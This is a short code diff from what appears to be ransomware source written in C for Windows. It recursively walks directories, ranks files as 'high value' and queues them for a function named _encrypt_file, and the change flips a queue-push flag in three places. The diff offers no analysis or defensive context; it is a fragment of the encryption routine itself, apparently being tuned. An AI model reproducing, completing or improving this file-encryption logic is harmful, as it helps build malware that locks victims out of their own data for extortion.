@@ -461,7 +461,7 @@ void find_files_recursive(LPCWSTR dirPath)
                     if (_ext_skip(fd.cFileName)) goto skip;
 
                     QUEUE* q = is_high_value(fd.cFileName) ? &que_h : &que_f;
-                    while (_que_push(q, localDir, FALSE) == 0) {
+                    while (_que_push(q, localDir, TRUE) == 0) {
                         INT iError = 0;
                         while (WCHAR* path = _que_pop(&que_h, FALSE, &iError)) {
                             _encrypt_file(path);
@@ -495,7 +495,7 @@ void find_paths_recursive(LPWSTR dirPath)
     if (_path_skip(dirPath)) return;
     INT iError;
     WCHAR* f_path;
-    while (_que_push(&que_p, dirPath, FALSE) == 0) {
+    while (_que_push(&que_p, dirPath, TRUE) == 0) {
         while ((f_path = _que_pop(&que_f, FALSE, &iError)) != 0) {
             _encrypt_file(f_path);
             _hfree(f_path);
@@ -532,7 +532,7 @@ void find_paths_recursive(LPWSTR dirPath)
                     lstrcatW(localDir, L"\\");
                     lstrcatW(localDir, fd.cFileName);
                     QUEUE* q = is_high_value(fd.cFileName) ? &que_h : &que_f;
-                    while (_que_push(q, localDir, FALSE) == 0);
+                    while (_que_push(q, localDir, TRUE) == 0);
                 }
             skip:;
             } while (FindNextFileW(hIter, &fd));
